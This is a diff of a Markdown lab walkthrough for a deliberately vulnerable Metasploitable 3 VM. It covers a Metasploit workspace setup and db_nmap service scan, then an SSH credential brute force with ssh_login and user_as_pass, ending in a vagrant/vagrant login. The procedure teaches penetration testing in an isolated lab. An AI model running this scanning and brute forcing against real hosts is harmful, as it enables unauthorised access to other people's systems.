@@ -21,21 +21,33 @@ Open your Kali Linux VM terminal and escalate to root.
 sudo su
 ```
 
+![Step 1 - Become Root](workspace_lab_images/page_1_img_2.png)
+
+---
+
 ### Step 2 — Start PostgreSQL Service
-Metasploit uses PostgreSQL as its backend database. Start the service and verify it's running.
+Metasploit uses PostgreSQL as its backend database. Start the service and verify it is running.
 
 ```bash
 service postgresql start
 service postgresql status
 ```
 
+![Step 2 - PostgreSQL Status](workspace_lab_images/page_1_img_3.png)
+
 > **Tip:** If the terminal freezes after checking status, press `Ctrl + C` to return to the prompt.
+
+---
 
 ### Step 3 — Initialize the MSF Database
 
 ```bash
 msfdb init
 ```
+
+![Step 3 - MSF DB Init](workspace_lab_images/page_2_img_1.png)
+
+---
 
 ### Step 4 — Launch msfconsole
 Use the `-q` flag to skip the banner and launch in quiet mode.
@@ -44,32 +56,49 @@ Use the `-q` flag to skip the banner and launch in quiet mode.
 msfconsole -q
 ```
 
+![Step 4 - Launch msfconsole](workspace_lab_images/page_2_img_2.png)
+
+---
+
 ### Step 5 — View Existing Workspaces
 Check which workspaces exist and which is currently active.
+
+```
 msf6 > workspace -v
-Workspaces
-current  name     hosts  services  vulns  creds  loots  notes
+```
 
+![Step 5 - View Workspaces](workspace_lab_images/page_2_img_3.png)
 
-
-   default  0      0         0      0      0      0
-
-
+---
 
 ### Step 6 — Create a New Workspace
 Create a workspace named `meta3` to store all reconnaissance data from the Metasploitable 3 target.
+
+```
 msf6 > workspace -a meta3
-[] Added workspace: meta3
-[] Workspace: meta3
+```
+
+![Step 6 - Create Workspace](workspace_lab_images/page_2_img_4.png)
+
+---
 
 ### Step 7 — Launch Metasploitable 3 & Find its IP
 Start your Metasploitable 3 VM and find its IPv4 address. Make sure both machines are on the same NAT Network.
 
+![Step 7 - Meta3 IP Address](workspace_lab_images/page_3_img_1.png)
+
 > **Note:** The IP `10.0.2.20` is from this lab environment. Your IP may differ — verify with `ipconfig` on the target.
+
+---
 
 ### Step 8 — Run db_nmap Against the Target
 Use `db_nmap` instead of plain `nmap` — it automatically saves results to your active workspace.
+
+```
 msf6 > db_nmap -p- -sV -O 10.0.2.20
+```
+
+![Step 8 - db_nmap Scan](workspace_lab_images/page_3_img_2.png)
 
 | Flag | Purpose |
 |------|---------|
@@ -79,20 +108,27 @@ msf6 > db_nmap -p- -sV -O 10.0.2.20
 
 > This scan can take up to 5 minutes.
 
+---
+
 ### Step 9 — Verify Workspace Was Updated
+
+```
 msf6 > workspace -v
-current  name     hosts  services  vulns  creds  loots  notes
-default  0      0         0      0      0      0
+```
 
-
-   meta3    1      19        0      0      0      2
-
-
+![Step 9 - Workspace Updated](workspace_lab_images/page_3_img_3.png)
 
 ✅ The meta3 workspace now shows **1 host** and **19 services** discovered.
 
+---
+
 ### Step 10 — View Open Ports & Services
+
+```
 msf6 > services
+```
+
+![Step 10 - Services List](workspace_lab_images/page_4_img_1.png)
 
 | Host | Port | Proto | Name | Info |
 |------|------|-------|------|------|
@@ -109,6 +145,8 @@ msf6 > services
 | 10.0.2.20 | 8585 | tcp | http | Apache httpd 2.2.21 (Win64) PHP/5.3.10 |
 | 10.0.2.20 | 49153 | tcp | msrpc | Microsoft Windows RPC |
 | 10.0.2.20 | 49154 | tcp | msrpc | Microsoft Windows RPC |
+
+---
 
 ### Part 1 Summary — Commands Used
 
@@ -141,6 +179,10 @@ SSH (port 22) was discovered during our Nmap scan. If weak or default credential
 sudo su
 ```
 
+![Step 1 - Become Root](ssh_lab_images/page_1_img_2.png)
+
+---
+
 ### Step 2 — Start PostgreSQL & Init MSF Database
 
 ```bash
@@ -148,7 +190,11 @@ service postgresql start
 msfdb init
 ```
 
+![Step 2 - Start Services](ssh_lab_images/page_1_img_3.png)
+
 > Since you already ran this in Part 1, it will detect the existing database and skip re-initialization.
+
+---
 
 ### Step 3 — Launch msfconsole
 
@@ -156,58 +202,107 @@ msfdb init
 msfconsole -q
 ```
 
+![Step 3 - Launch msfconsole](ssh_lab_images/page_2_img_1.png)
+
+---
+
 ### Step 4 — Switch to the Correct Workspace
+
+```
 msf6 > workspace -v
 msf6 > workspace meta3
+```
+
+![Step 4 - Switch Workspace](ssh_lab_images/page_2_img_2.png)
+
+---
 
 ### Step 5 — View Services & Search SSH Modules
+
+```
 msf6 > services
 msf6 > search type:aux ssh
+```
+
+![Step 5 - Search SSH Modules](ssh_lab_images/page_3_img_1.png)
 
 Look for module **#15** — `auxiliary/scanner/ssh/ssh_login`.
 
+---
+
 ### Step 6 — Load the ssh_login Module
+
+```
 msf6 > use 15
-msf6 auxiliary(scanner/ssh/ssh_login) >
+```
+
+![Step 6 - Load ssh_login](ssh_lab_images/page_3_img_2.png)
+
+---
 
 ### Step 7 — Review Options & Set Target IP
+
+```
 msf6 auxiliary(scanner/ssh/ssh_login) > options
 msf6 auxiliary(scanner/ssh/ssh_login) > set rhosts 10.0.2.20
+```
+
+![Step 7 - Module Options](ssh_lab_images/page_3_img_3.png)
+
+![Step 7 - Set RHOSTS](ssh_lab_images/page_3_img_4.png)
+
+---
 
 ### Step 8 — Set the Username Wordlist
+
+```
 msf6 auxiliary(scanner/ssh/ssh_login) > set user_file /usr/share/wordlists/metasploit/unix_users.txt
+```
+
+![Step 8 - Set User File](ssh_lab_images/page_4_img_1.png)
+
+---
 
 ### Step 9 — Set user_as_pass & Enable Verbose
+
+```
 msf6 auxiliary(scanner/ssh/ssh_login) > set user_as_pass true
 msf6 auxiliary(scanner/ssh/ssh_login) > set verbose true
+```
+
+![Step 9 - Set user_as_pass](ssh_lab_images/page_4_img_2.png)
+
+![Step 9.5 - Set Verbose](ssh_lab_images/page_4_img_3.png)
 
 > **Why `user_as_pass`?** Many systems use identical usernames and passwords (e.g., vagrant/vagrant). This tests that pattern across every username in the wordlist without needing a separate password file.
 
+---
+
 ### Step 10 — Run the Attack & Verify Results
+
+```
 msf6 auxiliary(scanner/ssh/ssh_login) > run
 msf6 auxiliary(scanner/ssh/ssh_login) > workspace -v
-current  name     hosts  services  vulns  creds  loots  notes
-default  0      0         0      0      0      0
+```
 
-
-   meta3    1      19        1      1      0      2
-
-
+![Step 10 - Workspace After Attack](ssh_lab_images/page_4_img_4.png)
 
 ✅ Vulns and creds both updated to **1** — credential successfully brute forced!
 
+---
+
 ### Step 11 — View Credentials & SSH Into the Target
+
+```
 msf6 auxiliary(scanner/ssh/ssh_login) > creds
-host       service         public   private  private_type
-
-10.0.2.20  22/tcp (ssh)    vagrant  vagrant  Password
-
-```bash
 ssh vagrant@10.0.2.20
-# password: vagrant
 ```
 
+![Step 11 - Credentials & SSH Access](ssh_lab_images/page_5_img_1.png)
+
 ✅ **Remote access achieved** — interactive shell on Metasploitable 3 via SSH.
+
+---
 
 ### Part 2 Summary — Commands Used
 
@@ -225,3 +320,5 @@ ssh vagrant@10.0.2.20
 | `run` | Execute the brute force attack |
 | `creds` | View discovered credentials |
 | `ssh user@<IP>` | Connect to the target via SSH |
+
+> **Challenge:** Now that you are SSH'd into Metasploitable 3, try creating a file on the target machine using the SSH connection. Can you also explore available commands using `help`?
